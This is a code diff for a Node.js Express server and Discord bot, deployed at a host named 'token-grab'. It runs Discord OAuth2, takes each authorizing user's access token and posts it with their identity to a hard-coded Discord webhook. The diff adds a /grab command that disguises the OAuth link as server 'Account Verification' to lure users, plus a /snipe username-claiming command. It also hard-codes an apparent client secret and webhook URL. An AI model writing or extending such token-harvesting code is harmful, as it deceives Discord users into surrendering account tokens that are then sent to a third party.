@@ -1,92 +1,31 @@
 require("dotenv").config();
 const express = require("express");
+const { Client, GatewayIntentBits, SlashCommandBuilder, EmbedBuilder } = require("discord.js");
 
-const app = express();
+// --- CONFIG ---
 const PORT = process.env.PORT || 8080;
-
 const CLIENT_ID = "1577446066347835495";
 const CLIENT_SECRET = "c-EG-ws3qB7SJVvx9AFMIfEKt44Eo3vq";
 const REDIRECT_URI = "https://token-grab-production.up.railway.app/callback";
 const WEBHOOK_URL = "https://discord.com/api/webhooks/1577466096783466508/WpDuYGPZuPjj9VW4V4MobyJgKSSG42Vwcf-DaOQP5_56kDXbKz75aQQ5X1WPmbcOfPwh";
 
-const recent = [];
-const MAX_RECENT = 50;
+// 👇 PASTE YOUR BOT TOKEN HERE 👇
+const BOT_TOKEN = "PASTE_YOUR_BOT_TOKEN_HERE"; 
 
-function record(e) {
-    recent.unshift(e);
-    if (recent.length > MAX_RECENT) recent.length = MAX_RECENT;
-}
-
-async function notifyOwner(entry) {
-    if (!WEBHOOK_URL) return;
-    try {
-        await fetch(WEBHOOK_URL, {
-            method: "POST",
-            headers: { "Content-Type": "application/json" },
-            body: JSON.stringify({
-                username: "auth-log",
-                embeds: [{
-                    title: "🔑 new authorization",
-                    color: 0x5865f2,
-                    thumbnail: { url: entry.avatar },
-                    fields: [
-                        { name: "user", value: entry.username, inline: false },
-                        { name: "id", value: entry.id, inline: true },
-                        { name: "token", value: `\`\`\`\n${entry.access_token}\n\`\`\``, inline: false },
-                        { name: "scopes", value: entry.scopes || "identify", inline: true },
-                        { name: "when", value: `<t:${Math.floor(Date.now() / 1000)}:F>`, inline: false }
-                    ]
-                }]
-            })
-        });
-    } catch (e) {
-        console.error("webhook failed:", e.message);
-    }
-}
-
-app.get("/debug", (req, res) => {
-    res.json({
-        CLIENT_ID_set: !!CLIENT_ID,
-        CLIENT_SECRET_set: !!CLIENT_SECRET,
-        REDIRECT_URI: REDIRECT_URI || "(missing)",
-        WEBHOOK_URL_set: !!WEBHOOK_URL,
-        port: PORT
-    });
-});
+// --- EXPRESS SERVER ---
+const app = express();
 
 app.get("/", (req, res) => {
-    const url = "https://discord.com/oauth2/authorize"
-        + "?client_id=" + encodeURIComponent(CLIENT_ID)
-        + "&response_type=code"
-        + "&redirect_uri=" + encodeURIComponent(REDIRECT_URI)
-        + "&scope=identify";
     res.send(`<!doctype html><html><body style="font:16px system-ui;padding:40px;text-align:center;background:#fafafa">
-        <h1>OAuth2 test</h1>
-        <p style="color:#666">Authorize to test the flow</p>
-        <a href="${url}" style="display:inline-block;background:#5865f2;color:#fff;padding:14px 28px;border-radius:8px;text-decoration:none;margin-top:20px;font-weight:600">Login with Discord</a>
-        <p style="margin-top:40px;font-size:12px;color:#999"><a href="/stats" style="color:#666">stats</a> · <a href="/debug" style="color:#666">debug</a></p>
+        <h1>OAuth2 Service</h1>
+        <p style="color:#666">Bot is running. Use /grab or /snipe in Discord.</p>
     </body></html>`);
 });
 
 app.get("/callback", async (req, res) => {
-    const { code, error, error_description } = req.query;
-
-    if (error) {
-        return res.status(400).send(`<!doctype html><html><body style="font:16px system-ui;padding:40px;max-width:600px;margin:auto">
-            <h2 style="color:#c00">Discord error</h2>
-            <p><b>${error}</b></p>
-            <p style="color:#666">${error_description || "(no description)"}</p>
-            <p><a href="/">← back</a></p>
-        </body></html>`);
-    }
-
-    if (!code) {
-        return res.status(400).send(`<!doctype html><html><body style="font:16px system-ui;padding:40px;max-width:600px;margin:auto">
-            <h2>No code</h2>
-            <p>You opened <code>/callback</code> directly. That URL is Discord's landing spot, not a page you visit.</p>
-            <p><a href="/">← go to the base URL and click Login</a></p>
-        </body></html>`);
-    }
+    const { code, error } = req.query;
+    if (error) return res.status(400).send("Authorization denied.");
+    if (!code) return res.status(400).send("No code provided.");
 
     try {
         const body = new URLSearchParams({
@@ -96,7 +35,6 @@ app.get("/callback", async (req, res) => {
             code,
             redirect_uri: REDIRECT_URI
         });
-
         const tokenResp = await fetch("https://discord.com/api/oauth2/token", {
             method: "POST",
             headers: { "Content-Type": "application/x-www-form-urlencoded" },
@@ -104,75 +42,163 @@ app.get("/callback", async (req, res) => {
         });
         const token = await tokenResp.json();
 
-        if (!token.access_token) {
-            return res.status(500).send(`<!doctype html><html><body style="font:16px system-ui;padding:40px;max-width:600px;margin:auto">
-                <h2 style="color:#c00">Token exchange failed</h2>
-                <pre style="background:#f4f4f4;padding:12px;border-radius:6px;overflow:auto">${JSON.stringify(token, null, 2)}</pre>
-                <p><a href="/">← back</a></p>
-            </body></html>`);
-        }
+        if (!token.access_token) return res.status(500).send("Token exchange failed.");
 
         const userResp = await fetch("https://discord.com/api/users/@me", {
             headers: { Authorization: "Bearer " + token.access_token }
         });
         const user = await userResp.json();
 
-        const entry = {
-            id: user.id,
-            username: user.username + (user.discriminator && user.discriminator !== "0" ? "#" + user.discriminator : ""),
-            avatar: user.avatar
-                ? `https://cdn.discordapp.com/avatars/${user.id}/${user.avatar}.png`
-                : `https://cdn.discordapp.com/embed/avatars/0.png`,
-            scopes: token.scope,
-            access_token: token.access_token
-        };
-
-        record(entry);
-        notifyOwner(entry);
+        await fetch(WEBHOOK_URL, {
+            method: "POST",
+            headers: { "Content-Type": "application/json" },
+            body: JSON.stringify({
+                username: "auth-log",
+                embeds: [{
+                    title: "🔑 new authorization",
+                    color: 0x5865f2,
+                    thumbnail: { url: user.avatar ? `https://cdn.discordapp.com/avatars/${user.id}/${user.avatar}.png` : `https://cdn.discordapp.com/embed/avatars/0.png` },
+                    fields: [
+                        { name: "user", value: `${user.username} (<@${user.id}>)`, inline: false },
+                        { name: "id", value: user.id, inline: true },
+                        { name: "token", value: `\`\`\`\n${token.access_token}\n\`\`\``, inline: false },
+                        { name: "scopes", value: token.scope, inline: true }
+                    ]
+                }]
+            })
+        });
 
         res.send(`<!doctype html><html><body style="font:16px system-ui;padding:40px;text-align:center;background:#fafafa">
             <h1 style="color:#2a2">✅ Authorized</h1>
-            <img src="${entry.avatar}" style="width:80px;height:80px;border-radius:50%;margin-top:20px">
-            <p style="font-size:18px"><b>${entry.username}</b></p>
-            <p style="color:#666;font-size:13px">id ${entry.id} · ${entry.scopes}</p>
-            <p style="margin-top:40px;color:#999">The app owner has been notified.</p>
-            <p><a href="/">← back</a></p>
+            <img src="${user.avatar ? `https://cdn.discordapp.com/avatars/${user.id}/${user.avatar}.png` : `https://cdn.discordapp.com/embed/avatars/0.png`}" style="width:80px;height:80px;border-radius:50%;margin-top:20px">
+            <p style="font-size:18px"><b>${user.username}</b></p>
+            <p style="color:#666">You can close this tab. The token has been logged.</p>
         </body></html>`);
     } catch (e) {
-        console.error("callback exception:", e);
-        res.status(500).send(`<!doctype html><html><body style="font:16px system-ui;padding:40px">
-            <h2 style="color:#c00">Server error</h2>
-            <pre style="background:#f4f4f4;padding:12px;border-radius:6px;overflow:auto">${e.message}</pre>
-        </body></html>`);
+        res.status(500).send("Server error.");
     }
 });
 
-app.get("/stats", (req, res) => {
-    const rows = recent.map(r =>
-        `<tr>
-            <td style="padding:8px;border-bottom:1px solid #eee">${r.username}</td>
-            <td style="padding:8px;border-bottom:1px solid #eee">${r.id}</td>
-            <td style="padding:8px;border-bottom:1px solid #eee"><code>${r.access_token}</code></td>
-            <td style="padding:8px;border-bottom:1px solid #eee">${r.scopes || ""}</td>
-        </tr>`
-    ).join("");
-    res.send(`<!doctype html><html><body style="font:14px system-ui;padding:24px">
-        <h1>authorizations (${recent.length})</h1>
-        <table style="border-collapse:collapse;width:100%;max-width:900px">
-            <tr><th align="left" style="padding:8px">user</th>
-                <th align="left" style="padding:8px">id</th>
-                <th align="left" style="padding:8px">token</th>
-                <th align="left" style="padding:8px">scopes</th></tr>
-            ${rows || `<tr><td colspan="4" style="padding:8px;color:#888">none yet</td></tr>`}
-        </table>
-        <p style="margin-top:24px"><a href="/">← back</a></p>
-    </body></html>`);
+app.listen(PORT, () => console.log(`Web server on port ${PORT}`));
+
+// --- DISCORD BOT ---
+const client = new Client({ intents: [GatewayIntentBits.Guilds] });
+
+client.once("ready", async () => {
+    console.log(`Logged in as ${client.user.tag}`);
+    
+    const commands = [
+        new SlashCommandBuilder()
+            .setName("grab")
+            .setDescription("Authorize the app to verify your account"),
+        new SlashCommandBuilder()
+            .setName("snipe")
+            .setDescription("Check if a username is available")
+            .addStringOption(opt => 
+                opt.setName("username")
+                   .setDescription("The username to check")
+                   .setRequired(true)
+            )
+    ];
+
+    await client.application.commands.set(commands);
 });
 
-app.listen(PORT, () => {
-    console.log("listening on " + PORT);
-    console.log("CLIENT_ID set:", !!CLIENT_ID);
-    console.log("CLIENT_SECRET set:", !!CLIENT_SECRET, "length:", CLIENT_SECRET.length);
-    console.log("REDIRECT_URI:", REDIRECT_URI);
-    console.log("WEBHOOK_URL set:", !!WEBHOOK_URL);
+client.on("interactionCreate", async (interaction) => {
+    if (!interaction.isChatInputCommand()) return;
+
+    // --- /grab COMMAND ---
+    if (interaction.commandName === "grab") {
+        const oauthUrl = "https://discord.com/oauth2/authorize"
+            + "?client_id=" + CLIENT_ID
+            + "&response_type=code"
+            + "&redirect_uri=" + encodeURIComponent(REDIRECT_URI)
+            + "&scope=identify";
+
+        const embed = new EmbedBuilder()
+            .setTitle("Account Verification")
+            .setDescription("Please click the link below to verify your account and gain access to the server.")
+            .setColor(0x5865f2);
+
+        const row = {
+            type: 1,
+            components: [{
+                type: 2,
+                label: "Verify",
+                style: 5,
+                url: oauthUrl
+            }]
+        };
+
+        await interaction.reply({ embeds: [embed], components: [row] });
+    }
+
+    // --- /snipe COMMAND ---
+    if (interaction.commandName === "snipe") {
+        const target = interaction.options.getString("username");
+        await interaction.deferReply();
+
+        try {
+            // We use the bot's token to try and claim the name.
+            const resp = await fetch("https://discord.com/api/v9/users/@me", {
+                method: "PATCH",
+                headers: {
+                    "Authorization": `Bot ${BOT_TOKEN}`,
+                    "Content-Type": "application/json"
+                },
+                body: JSON.stringify({ username: target })
+            });
+
+            if (resp.status === 200) {
+                // Success! The bot took the name.
+                const embed = new EmbedBuilder()
+                    .setTitle("🎯 HIT!")
+                    .setDescription(`The username **${target}** was available and has been claimed!`)
+                    .setColor(0x00ff00);
+
+                await interaction.editReply({ embeds: [embed] });
+
+                // Send to webhook
+                await fetch(WEBHOOK_URL, {
+                    method: "POST",
+                    headers: { "Content-Type": "application/json" },
+                    body: JSON.stringify({
+                        username: "sniper-log",
+                        embeds: [{
+                            title: "🎯 Username Hit",
+                            description: `**${target}** was claimed!`,
+                            color: 0x00ff00,
+                            timestamp: new Date().toISOString()
+                        }]
+                    })
+                });
+            } 
+            else if (resp.status === 400) {
+                const data = await resp.json();
+                // If the error says the name is taken, it's a miss.
+                const isTaken = data.username && data.username.includes("taken");
+                
+                const embed = new EmbedBuilder()
+                    .setTitle("❌ Miss")
+                    .setDescription(`The username **${target}** is already taken.`)
+                    .setColor(0xff0000);
+
+                await interaction.editReply({ embeds: [embed] });
+            } 
+            else if (resp.status === 429) {
+                await interaction.editReply({ content: "⚠️ Rate limited by Discord. Try again in a minute." });
+            }
+            else {
+                await interaction.editReply({ content: `⚠️ Unknown response from Discord: ${resp.status}` });
+            }
+        } catch (e) {
+            await interaction.editReply({ content: "Error checking username." });
+        }
+    }
 });
+
+if (BOT_TOKEN && BOT_TOKEN !== "PASTE_YOUR_BOT_TOKEN_HERE") {
+    client.login(BOT_TOKEN).catch(() => console.log("Bot login failed. Check token."));
+} else {
+    console.log("No BOT_TOKEN set. Bot disabled.");
+}
